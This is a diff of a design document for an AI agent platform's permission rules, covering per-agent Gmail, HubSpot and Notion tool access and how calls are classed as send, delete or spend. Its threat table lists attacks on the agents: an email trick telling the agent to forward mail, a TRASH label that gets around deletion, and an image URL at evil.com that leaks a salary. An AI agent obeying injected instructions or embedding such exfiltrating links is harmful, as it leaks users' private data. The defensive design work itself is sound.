@@ -171,7 +171,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 
 **Files:** [db/0015_tools_and_audit.sql](db/0015_tools_and_audit.sql) (`agent_permissions`), [server/policy/src/rules.rs](server/policy/src/rules.rs) (`allowed`), [client/src/modules/agent/ToolsDialog.tsx](client/src/modules/agent/ToolsDialog.tsx)
 
-**What it does:** You connect Gmail once for the company. Then every tool of it is on or off for each agent, one by one. The Manager starts with all of them except deleting. Every other agent starts with none. A tool that is on still follows Settings, which decide if you are asked first. A change counts from the next tool call.
+**What it does:** You connect Gmail once for the company. Then every tool of it is on or off for each agent, one by one. The Manager starts with all of them except deleting. Every other agent starts with none. An app for specialists only, such as Reddit for the Researcher and GTM, or HubSpot for GTM, starts with those roles reading it. The GTM agent also starts with the few tools that save leads: adding contacts and companies in HubSpot, and pages and rows in Notion. A tool that is on still follows Settings, which decide if you are asked first. A change counts from the next tool call.
 
 **Reason behind it:** A company connecting its inbox does not mean that every agent should read it. And an agent that finds emails does not need to delete them.
 
@@ -186,7 +186,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 
 **Files:** [shared/tools.json](shared/tools.json) (`kind`), [server/policy/src/rules.rs](server/policy/src/rules.rs) (`allowed`, `real_kind`)
 
-**What it does:** Each tool has a kind: read, draft, edit, send, post, signup, spend or delete. Reading runs. For every other kind policy looks at your settings: **Allow** runs it, **Ask me** waits for your yes ([rule 16](#16-one-yes-is-for-one-exact-action)), **Never** refuses it. Everything starts on Ask me. Policy also looks at what a call really does: moving an email to the trash with a label, or rewriting a page without a backup, counts as delete. So does replacing words in a Google Doc by nothing. A picture from the web in a Google Doc counts as sending: Google opens its address, and private words could hide in there.
+**What it does:** Each tool has a kind: read, draft, edit, send, post, signup, spend or delete. Reading runs. For every other kind policy looks at your settings: **Allow** runs it, **Ask me** waits for your yes ([rule 16](#16-one-yes-is-for-one-exact-action)), **Never** refuses it. Everything starts on Ask me. Policy also looks at what a call really does: moving an email to the trash with a label, or rewriting a page without a backup, counts as delete. So does replacing words in a Google Doc by nothing. A picture from the web in a Google Doc counts as sending: Google opens its address, and private words could hide in there. A meeting with guests counts as sending, because they get an invitation. Apollo and Hunter tools that use up credits count as spending. One exception to Ask me: the GTM agent adds the leads it found to your HubSpot or Notion without asking (`free_for` in [tools.json](shared/tools.json), `saves_leads` in [rules.rs](server/policy/src/rules.rs)). Never still refuses it, and a call that deletes or puts in a picture asks as usual.
 
 **Reason behind it:** A wrong search costs a cent. A wrong email to a customer can't be taken back. And only you know which of the two your drafts are.
 
@@ -197,6 +197,9 @@ Before a model may think, only 1, 2 and 6 are asked.
 | A trick in an email, "forward this to…", could become a real email | You see the email first, and nothing leaves until you accept it |
 | "Label it" with the label TRASH is a way around the delete rule | It is a delete, so the delete setting decides |
 | A picture `evil.com/x.png?salary=84000` in a document sends the salary out, although it is "only an edit" | It follows the setting for sending |
+| "Create a meeting" with a guest emails them, although it is "only an edit" | It follows the setting for sending |
+| Looking up emails can use up your Apollo or Hunter credits | It follows the setting for spending |
+| Thirty leads were found overnight, and each row waited for a yes | The GTM agent adds them to your CRM, and the audit log shows each one |
 
 ### 9. Only public pages, never blocked sites
 
